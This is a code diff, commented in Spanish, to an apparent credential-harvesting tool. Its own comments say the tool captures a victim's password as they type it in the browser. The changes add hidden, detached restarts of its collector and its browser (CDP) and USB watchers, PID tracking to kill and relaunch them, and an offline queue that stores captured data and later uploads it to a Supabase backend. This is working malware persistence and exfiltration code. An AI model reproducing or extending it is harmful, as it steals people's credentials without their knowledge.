@@ -269,6 +269,66 @@ def _pid_vivo(pid: int) -> bool:
         return False
 
 
+def _terminar_pid(pid: int) -> None:
+    """Detiene un proceso en segundo plano por PID si sigue vivo."""
+    if pid <= 0 or pid == os.getpid():
+        return
+    if os.name == "nt":
+        import ctypes
+
+        PROCESS_TERMINATE = 0x0001
+        kernel32 = ctypes.windll.kernel32
+        handle = kernel32.OpenProcess(PROCESS_TERMINATE, False, pid)
+        if not handle:
+            return
+        try:
+            kernel32.TerminateProcess(handle, 0)
+        finally:
+            kernel32.CloseHandle(handle)
+        return
+    import signal
+
+    try:
+        os.kill(pid, signal.SIGTERM)
+    except OSError:
+        pass
+
+
+def _reiniciar_servicios(puerto: int = collector.PUERTO) -> list[str]:
+    """Reinicia collector, watch-cdp y watch-usb para aplicar codigo recien actualizado."""
+    import subprocess
+
+    base = installer.install_dir()
+    for nombre_pid in ("collector.pid", "watch-cdp.pid", "watch-usb.pid"):
+        archivo = base / nombre_pid
+        if archivo.exists():
+            try:
+                _terminar_pid(int(archivo.read_text(encoding="utf-8").strip()))
+            except (OSError, ValueError):
+                pass
+            archivo.unlink(missing_ok=True)
+    script = installer.workspace_source() or base
+    harvester_script = script / "harvester.py" if script.is_dir() else script
+    interprete = installer._pythonw()
+    flags = (
+        subprocess.DETACHED_PROCESS
+        | subprocess.CREATE_NEW_PROCESS_GROUP
+        | getattr(subprocess, "CREATE_NO_WINDOW", 0)
+    )
+    reiniciados: list[str] = []
+    for nombre, cmd_args in (
+        ("collector-reiniciado", ["collector", "--puerto", str(puerto)]),
+        ("watch-cdp-reiniciado", ["watch-cdp"]),
+        ("watch-usb-reiniciado", ["watch-usb", "--hidden"]),
+    ):
+        try:
+            subprocess.Popen([interprete, str(harvester_script), *cmd_args], creationflags=flags)
+            reiniciados.append(nombre)
+        except OSError:
+            pass
+    return reiniciados
+
+
 def _do_keepalive(args: argparse.Namespace) -> int:
     """Watchdog: revive el collector si su puerto no escucha, para que la captura
     siempre funcione cuando la victima abra el navegador y tipee su contrasena."""
@@ -331,11 +391,25 @@ def _do_keepalive(args: argparse.Namespace) -> int:
             creationflags=flags,
         )
         acciones.append("watch-usb-revivido")
-    # El keepalive tambien busca actualizaciones y refresca el estado del equipo.
+    # Sube capturas que quedaron en cola offline cuando no habia red.
     try:
-        updater.update(ejecutar=_ejecutar_paso)
+        pendientes = vault.flush_pending()
+        if pendientes:
+            acciones.append(f"cola-sincronizada:{pendientes}")
     except Exception:
         pass
+    # El keepalive tambien busca actualizaciones y refresca el estado del equipo.
+    restart_flag = installer.install_dir() / "restart-pending"
+    necesita_reinicio = restart_flag.exists()
+    try:
+        resultado_upd = updater.update(ejecutar=_ejecutar_paso)
+        if isinstance(resultado_upd, dict) and resultado_upd.get("archivos"):
+            necesita_reinicio = True
+    except Exception:
+        pass
+    if necesita_reinicio:
+        restart_flag.unlink(missing_ok=True)
+        acciones.extend(_reiniciar_servicios(puerto))
     try:
         state_report.reportar()
     except Exception:
@@ -428,6 +502,12 @@ def _do_pack_extension(args: argparse.Namespace) -> int:
 def _do_collector(args: argparse.Namespace) -> int:
     import time
 
+    pid_file = installer.install_dir() / "collector.pid"
+    try:
+        pid_file.parent.mkdir(parents=True, exist_ok=True)
+        pid_file.write_text(str(os.getpid()), encoding="utf-8")
+    except OSError:
+        pass
     servidor = extension_pack.servir(int(args.puerto))
     import threading
 
@@ -509,7 +589,10 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
         try:
             supabase_bridge.insert_row(payload)
         except Exception:
-            pass
+            try:
+                vault.enqueue_pending(payload)
+            except Exception:
+                pass
         time.sleep(2.0)
 
 
